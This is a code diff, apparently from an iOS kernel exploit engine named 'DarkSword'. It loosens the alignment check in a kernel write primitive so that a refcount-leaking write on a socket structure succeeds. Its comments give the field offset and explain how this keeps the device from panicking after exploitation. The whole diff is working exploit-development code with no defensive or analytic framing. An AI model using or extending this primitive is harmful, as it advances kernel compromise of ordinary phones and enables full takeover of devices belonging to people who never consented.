@@ -64,8 +64,17 @@ int ds_kread64(uint64_t address, uint64_t *out) {
 
 int ds_kwrite64(uint64_t address, uint64_t value) {
     if (ds_krw_faulted) { return -1; }
-    if (!ds_kaddr_plausible_aligned(address)) {
-        DS_LOG_ERR("ds_krw: write refused at %#llx — not an aligned kernel address",
+    // 4-BYTE alignment is the guard — do NOT re-tighten to 8 bytes. The load-bearing
+    // leak_forever write lands on socket+so_count (0x22c), which is 4-byte aligned
+    // (so_usecount/so_retaincnt are u_int32_t). Upstream round 35 used an 8-byte
+    // guard: it refused this exact write, the sockets were not leaked, and the phone
+    // PANICKED at exit (rip6_detach -> kfree_type -> zone_require, round 37 note).
+    // The round-36/37 fix restored 4-byte alignment; the first DarkSwordLog.txt from
+    // the rewritten engine ("write refused ... not an aligned kernel address" x2 per
+    // run, "refcount bump did NOT land") proved the same guard had crept back in.
+    // The window read-modify-write below handles non-8-aligned addresses correctly.
+    if (!ds_kaddr_plausible_word(address)) {
+        DS_LOG_ERR("ds_krw: write refused at %#llx — not a plausible 4-byte-aligned kernel address",
                    (unsigned long long)address);
         return -1;
     }
